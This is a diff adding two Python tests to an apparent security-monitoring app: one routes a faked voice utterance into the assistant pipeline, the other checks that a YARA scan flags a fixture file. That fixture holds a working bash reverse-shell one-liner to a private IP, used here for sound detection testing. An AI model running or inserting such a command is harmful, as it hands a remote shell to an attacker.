@@ -61,6 +61,38 @@ def test_ai_bridge_async_reply(env):
     assert r[0]["action"]["type"] == "confirm_command"
 
 
+def test_voice_question_is_answered_through_the_assistant(env, monkeypatch):
+    """A recognised utterance goes into the same assistant pipeline as typed text."""
+    import threading
+    from backend.ai import voice
+    from backend.services.monitor_bridge import MonitorBridge
+    from backend.services.domain_bridges import AIBridge
+
+    class FakeListener:
+        def __init__(self, lang, on_partial, on_final, on_error, argv=None):
+            self.lang, self._final, self._partial = lang, on_final, on_partial
+            self.running = False
+        def start(self):
+            self.running = True
+            threading.Timer(0.1, lambda: (self._partial("analyze"), self._final("analyze this system"))).start()
+        def stop(self):
+            self.running = False
+
+    monkeypatch.setattr(voice, "status", lambda lang: {"stt": True, "tts": False, "reason": "", "model": "x", "language": lang})
+    monkeypatch.setattr(voice, "Listener", FakeListener)
+    cfg, db = env
+    ai = AIBridge(cfg, db, MonitorBridge(cfg, simulation=True))
+    heard = []
+    ai.finalTranscript.connect(heard.append)
+    ai.startListening()
+    r = wait_for(ai.reply)
+    assert heard == ["analyze this system"]
+    assert r and r[0]["tool"] == "system_summary"
+    ai.setVoiceLanguage("fa")
+    assert ai.voiceLanguage == "fa" and cfg.get("ai.voice_language") == "fa"
+    ai.shutdown()
+
+
 def test_pentest_bridge_requires_authorization(env):
     from backend.services.domain_bridges import PentestBridge
     cfg, db = env
@@ -103,3 +135,16 @@ def test_monitor_bridge_history(env):
     assert not m.simulated
     assert len(m.cpuHistory) == cfg.get("monitoring.history_points")
     assert m.snapshot["source"] == "live"
+
+
+@pytest.mark.skipif(not shutil.which("yara"), reason="yara not installed")
+def test_blueteam_bridge_runs_job_and_records_it(env, tmp_path):
+    from backend.services.domain_bridges import BlueTeamBridge
+    cfg, db = env
+    (tmp_path / "x.sh").write_text("bash -i >& /dev/tcp/10.0.0.1/4444 0>&1\n")
+    b = BlueTeamBridge(db)
+    assert "terminal" in b.run("chkrootkit", "", "")          # root job refused
+    assert b.run("yara-scan", str(tmp_path), "") == ""
+    r = wait_for(b.finished, 60000)
+    assert r and r[0]["level"] == "warning" and "Reverse_Shell" in r[0]["output"]
+    assert any(s["tool"] == "blue:yara-scan" for s in db.scans(10))
